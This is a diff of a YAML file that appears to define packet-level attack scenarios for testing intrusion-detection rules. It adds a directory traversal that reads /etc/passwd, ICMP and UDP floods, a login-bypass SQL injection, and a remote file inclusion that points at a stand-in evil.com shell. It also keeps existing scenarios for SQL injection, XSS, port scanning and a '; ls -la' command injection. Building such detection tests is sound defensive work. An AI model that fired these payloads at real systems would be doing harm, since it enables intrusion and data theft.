@@ -2,12 +2,16 @@
   name: "SQL Injection Test"
   description: "Test SQL injection detection with UNION SELECT payload"
   injection_time: 5  # seconds from start
+  perform_tcp_handshake: true  # Perform TCP 3-way handshake before sending data
   packets:
     - src_ip: "192.168.1.100"
       dst_ip: "192.168.1.1"
       src_port: 54321
       dst_port: 80
       protocol: "TCP"
+      ttl: 64  # Time-to-live value
+      tcp_flags: "PA"  # PSH+ACK flags for data packets
+      close_connection: true  # Perform FIN handshake after data
       payload: "GET /search?q=test' UNION SELECT 1,2,3-- HTTP/1.1\r\nHost: example.com\r\n\r\n"
       delay: 0.1
 
@@ -15,25 +19,32 @@
   name: "XSS Test"
   description: "Test XSS detection with script tag payload"
   injection_time: 10  # seconds from start
+  perform_tcp_handshake: true
   packets:
     - src_ip: "192.168.1.100"
       dst_ip: "192.168.1.1"
       src_port: 54322
       dst_port: 80
       protocol: "TCP"
+      ttl: 64
+      tcp_flags: "PA"
+      close_connection: true
       payload: "GET /comment?text=<script>alert('XSS')</script> HTTP/1.1\r\nHost: example.com\r\n\r\n"
       delay: 0.1
 
 - id: "attack_003"
-  name: "Port Scan Test"
+  name: "Port Scan Test (SYN Scan)"
   description: "Test port scan detection with SYN packets to multiple ports"
   injection_time: 15  # seconds from start
+  perform_tcp_handshake: false  # SYN scan doesn't complete handshake
   packets:
     - src_ip: "192.168.1.100"
       dst_ip: "192.168.1.1"
       src_port: 54323
       dst_port: 22
       protocol: "TCP"
+      ttl: 64
+      tcp_flags: "S"  # SYN flag only for port scanning
       payload: ""
       delay: 0.05
     - src_ip: "192.168.1.100"
@@ -41,6 +52,8 @@
       src_port: 54324
       dst_port: 80
       protocol: "TCP"
+      ttl: 64
+      tcp_flags: "S"
       payload: ""
       delay: 0.05
     - src_ip: "192.168.1.100"
@@ -48,6 +61,8 @@
       src_port: 54325
       dst_port: 443
       protocol: "TCP"
+      ttl: 64
+      tcp_flags: "S"
       payload: ""
       delay: 0.05
     - src_ip: "192.168.1.100"
@@ -55,6 +70,8 @@
       src_port: 54326
       dst_port: 3306
       protocol: "TCP"
+      ttl: 64
+      tcp_flags: "S"
       payload: ""
       delay: 0.05
 
@@ -62,12 +79,16 @@
   name: "Brute Force Test"
   description: "Test brute force detection with multiple failed login attempts"
   injection_time: 20  # seconds from start
+  perform_tcp_handshake: true
   packets:
     - src_ip: "192.168.1.100"
       dst_ip: "192.168.1.1"
       src_port: 54327
       dst_port: 22
       protocol: "TCP"
+      ttl: 64
+      tcp_flags: "PA"
+      close_connection: true
       payload: "SSH-2.0-OpenSSH_8.9\r\n"
       delay: 0.5
     - src_ip: "192.168.1.100"
@@ -75,6 +96,9 @@
       src_port: 54328
       dst_port: 22
       protocol: "TCP"
+      ttl: 64
+      tcp_flags: "PA"
+      close_connection: true
       payload: "SSH-2.0-OpenSSH_8.9\r\n"
       delay: 0.5
     - src_ip: "192.168.1.100"
@@ -82,6 +106,9 @@
       src_port: 54329
       dst_port: 22
       protocol: "TCP"
+      ttl: 64
+      tcp_flags: "PA"
+      close_connection: true
       payload: "SSH-2.0-OpenSSH_8.9\r\n"
       delay: 0.5
 
@@ -89,11 +116,148 @@
   name: "Command Injection Test"
   description: "Test command injection detection with shell commands"
   injection_time: 25  # seconds from start
+  perform_tcp_handshake: true
   packets:
     - src_ip: "192.168.1.100"
       dst_ip: "192.168.1.1"
       src_port: 54330
       dst_port: 80
       protocol: "TCP"
+      ttl: 64
+      tcp_flags: "PA"
+      close_connection: true
       payload: "GET /ping?host=127.0.0.1; ls -la HTTP/1.1\r\nHost: example.com\r\n\r\n"
+      delay: 0.1
+
+- id: "attack_006"
+  name: "Directory Traversal Test"
+  description: "Test directory traversal detection with ../ sequences"
+  injection_time: 30  # seconds from start
+  perform_tcp_handshake: true
+  packets:
+    - src_ip: "192.168.1.100"
+      dst_ip: "192.168.1.1"
+      src_port: 54331
+      dst_port: 80
+      protocol: "TCP"
+      ttl: 64
+      tcp_flags: "PA"
+      close_connection: true
+      payload: "GET /download?file=../../../etc/passwd HTTP/1.1\r\nHost: example.com\r\n\r\n"
+      delay: 0.1
+
+- id: "attack_007"
+  name: "ICMP Flood Test (Ping Flood)"
+  description: "Test ICMP flood detection with multiple ICMP echo requests"
+  injection_time: 35  # seconds from start
+  packets:
+    - src_ip: "192.168.1.100"
+      dst_ip: "192.168.1.1"
+      protocol: "ICMP"
+      ttl: 64
+      icmp_type: 8  # Echo request
+      icmp_code: 0
+      payload: "ABCDEFGHIJKLMNOPQRSTUVWXYZ"
+      delay: 0.01
+    - src_ip: "192.168.1.100"
+      dst_ip: "192.168.1.1"
+      protocol: "ICMP"
+      ttl: 64
+      icmp_type: 8
+      icmp_code: 0
+      payload: "ABCDEFGHIJKLMNOPQRSTUVWXYZ"
+      delay: 0.01
+    - src_ip: "192.168.1.100"
+      dst_ip: "192.168.1.1"
+      protocol: "ICMP"
+      ttl: 64
+      icmp_type: 8
+      icmp_code: 0
+      payload: "ABCDEFGHIJKLMNOPQRSTUVWXYZ"
+      delay: 0.01
+    - src_ip: "192.168.1.100"
+      dst_ip: "192.168.1.1"
+      protocol: "ICMP"
+      ttl: 64
+      icmp_type: 8
+      icmp_code: 0
+      payload: "ABCDEFGHIJKLMNOPQRSTUVWXYZ"
+      delay: 0.01
+    - src_ip: "192.168.1.100"
+      dst_ip: "192.168.1.1"
+      protocol: "ICMP"
+      ttl: 64
+      icmp_type: 8
+      icmp_code: 0
+      payload: "ABCDEFGHIJKLMNOPQRSTUVWXYZ"
+      delay: 0.01
+
+- id: "attack_008"
+  name: "UDP Flood Test"
+  description: "Test UDP flood detection with multiple UDP packets"
+  injection_time: 40  # seconds from start
+  packets:
+    - src_ip: "192.168.1.100"
+      dst_ip: "192.168.1.1"
+      src_port: 54332
+      dst_port: 53  # DNS port
+      protocol: "UDP"
+      ttl: 64
+      payload: "\x00\x01\x01\x00\x00\x01\x00\x00\x00\x00\x00\x00\x03www\x07example\x03com\x00\x00\x01\x00\x01"
+      delay: 0.001
+    - src_ip: "192.168.1.100"
+      dst_ip: "192.168.1.1"
+      src_port: 54333
+      dst_port: 53
+      protocol: "UDP"
+      ttl: 64
+      payload: "\x00\x02\x01\x00\x00\x01\x00\x00\x00\x00\x00\x00\x03www\x07example\x03com\x00\x00\x01\x00\x01"
+      delay: 0.001
+    - src_ip: "192.168.1.100"
+      dst_ip: "192.168.1.1"
+      src_port: 54334
+      dst_port: 53
+      protocol: "UDP"
+      ttl: 64
+      payload: "\x00\x03\x01\x00\x00\x01\x00\x00\x00\x00\x00\x00\x03www\x07example\x03com\x00\x00\x01\x00\x01"
+      delay: 0.001
+
+- id: "attack_009"
+  name: "HTTP POST SQL Injection Test"
+  description: "Test SQL injection in HTTP POST body"
+  injection_time: 45  # seconds from start
+  perform_tcp_handshake: true
+  packets:
+    - src_ip: "192.168.1.100"
+      dst_ip: "192.168.1.1"
+      src_port: 54335
+      dst_port: 80
+      protocol: "TCP"
+      ttl: 64
+      tcp_flags: "PA"
+      close_connection: true
+      payload: |
+        POST /login HTTP/1.1
+        Host: example.com
+        Content-Type: application/x-www-form-urlencoded
+        Content-Length: 49
+
+        username=admin' OR '1'='1'-- &password=anything
+      delay: 0.1
+
+- id: "attack_010"
+  name: "File Inclusion Test"
+  description: "Test local/remote file inclusion detection"
+  injection_time: 50  # seconds from start
+  perform_tcp_handshake: true
+  packets:
+    - src_ip: "192.168.1.100"
+      dst_ip: "192.168.1.1"
+      src_port: 54336
+      dst_port: 80
+      protocol: "TCP"
+      ttl: 64
+      tcp_flags: "PA"
+      close_connection: true
+      payload: "GET /page?include=http://evil.com/shell.php HTTP/1.1\r\nHost: example.com\r\n\r\n"
       delay: 0.1
